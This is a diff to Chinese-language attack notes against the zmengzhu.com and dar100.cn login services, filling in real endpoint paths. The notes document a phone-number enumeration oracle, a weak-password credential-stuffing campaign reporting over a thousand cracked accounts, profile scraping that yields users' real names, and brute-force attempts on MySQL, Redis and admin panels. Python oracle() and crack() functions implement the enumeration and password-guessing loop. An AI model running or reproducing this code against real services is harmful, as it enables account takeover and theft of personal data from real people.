@@ -6,7 +6,7 @@
 ## 1. 入口与 oracle（核心）
 
 ```
-POST https://u.zmengzhu.com<WORKDIR>/login
+POST https://u.zmengzhu.com/home/user/login
 Content-Type: application/x-www-form-urlencoded
 Referer: https://u.zmengzhu.com/
 body: phone=<11位>&password=<明文>&jump=&from=1
@@ -26,7 +26,7 @@ body: phone=<11位>&password=<明文>&jump=&from=1
 ## 2. 登录后拿到的档案
 
 ```
-GET https://u.zmengzhu.com<WORKDIR>/info      (Cookie: MZSID=<sid>)
+GET https://u.zmengzhu.com/home/user/info      (Cookie: MZSID=<sid>)
 ```
 
 ```json
@@ -63,7 +63,7 @@ GET https://u.zmengzhu.com<WORKDIR>/info      (Cookie: MZSID=<sid>)
  → 弱口令撞库（10 条字典）
      · 已知凭据子集 256 个 → 79 命中 = 31%
      · 全量跑到 1,144 命中时命中率仍在 30% 量级
- → 撞开账号拉 <WORKDIR>/info
+ → 撞开账号拉 /home/user/info
      · signature 有内容约 18%
      · recommend_uid 全部 == 1（0 个例外）
 ```
@@ -98,7 +98,7 @@ GET https://u.zmengzhu.com<WORKDIR>/info      (Cookie: MZSID=<sid>)
 ### 4.2 商家端 `b.zmengzhu.com` / 商家登录 `nu.zmengzhu.com`
 
 - `b.zmengzhu.com/login` → 302 → `nu.zmengzhu.com`（统一登录/注册/找回密码门户）。
-- 登录接口就是 §1 那个 `u.zmengzhu.com<WORKDIR>/login`（同一个后端），**但普通用户登录成功后跳 `www.zmengzhu.com` 官网**，进不了商家端。
+- 登录接口就是 §1 那个 `u.zmengzhu.com/home/user/login`（同一个后端），**但普通用户登录成功后跳 `www.zmengzhu.com` 官网**，进不了商家端。
 - 未登录/非商家访问 `b.zmengzhu.com` 会直接 302 回官网，SPA 不加载 → 抓不到它的请求签名。
 - `/api/*` 三层校验（HTTP 恒 200，靠 msg 递进）：
   ```
@@ -124,9 +124,9 @@ t.dar100.cn          入口
 ```
 
 - `admin.t.dar100.cn/admin/login/index` = **「运营管理平台 | User Login」**，与 `mz.zmengzhu.com/admin` 同一套 Metronic 代码、同样的用户名限速。
-- 用户端 config 块（`var config = {...}`）直接给出全部接口：`verify_url:<WORKDIR>/sms`、`register_post_url:<WORKDIR>/register`、`login_post_url:<WORKDIR>/login`、`findPwd_post_url:<WORKDIR>/findPwd`、`perfectInfo_post_url:<WORKDIR>/perfectInfo`、`account_url:http://b.t.dar100.cn/#/account`。
-- `<WORKDIR>/sms` 只要图形验证码，**对任意手机号都回 `{"code":200,"msg":"ok"}`**（不校验是否注册）→ 发码侧没有用户存在性 oracle。
-- `<WORKDIR>/findPwd` 参数 `phone/vcode/password/repassword/captcha`；验证码校验**先于**用户查询（不存在的号也回“手机验证码错误”）→ 无法用找回密码口做用户枚举；固定码 `123456`/`111111`/`000000` 全错。
+- 用户端 config 块（`var config = {...}`）直接给出全部接口：`verify_url:/home/vcode/sms`、`register_post_url:/home/user/register`、`login_post_url:/home/user/login`、`findPwd_post_url:/home/user/findPwd`、`perfectInfo_post_url:/home/user/perfectInfo`、`account_url:http://b.t.dar100.cn/#/account`。
+- `/home/vcode/sms` 只要图形验证码，**对任意手机号都回 `{"code":200,"msg":"ok"}`**（不校验是否注册）→ 发码侧没有用户存在性 oracle。
+- `/home/user/findPwd` 参数 `phone/vcode/password/repassword/captcha`；验证码校验**先于**用户查询（不存在的号也回“手机验证码错误”）→ 无法用找回密码口做用户枚举；固定码 `123456`/`111111`/`000000` 全错。
 - MySQL：`root` + 9 个常见用户名 × 15 个口令全 1045 拒绝；Redis：13 个口令 AUTH 全拒。
 - Go 服务：`:8000/ping` → `{"ping":"pong"}` 且 `/debug/pprof/*` 存在但**全路径被 token 中间件挡**（`{"error":"Token error"}`，query `token=` 五种值无效）；`:8001/ping` → `{"code":200,"data":"pong","msg":"success"}`。
 
@@ -165,7 +165,7 @@ def oracle(ph):
                       "X-Requested-With":"XMLHttpRequest",
                       "Content-Type":"application/x-www-form-urlencoded",
                       "Referer":H+"/"})
-    r = s.post(H+"<WORKDIR>/login",
+    r = s.post(H+"/home/user/login",
                data={"phone":ph,"password":"__probe__x","jump":"","from":1},
                verify=False, timeout=12)
     return r.json()  # 手机号不存在 / 用户密码错误
@@ -173,11 +173,11 @@ def oracle(ph):
 def crack(ph):
     for pw in DICTS:
         s = requests.Session(); s.headers.update({...同上...})
-        j = s.post(H+"<WORKDIR>/login",
+        j = s.post(H+"/home/user/login",
                    data={"phone":ph,"password":pw,"jump":"","from":1},
                    verify=False, timeout=12).json()
         if j.get("code") == 200:
-            info = s.get(H+"<WORKDIR>/info", verify=False, timeout=10).json()["data"]
+            info = s.get(H+"/home/user/info", verify=False, timeout=10).json()["data"]
             return pw, info   # info["signature"] = 真名
         if "不存在" in str(j.get("msg","")): return None, None
     return None, None
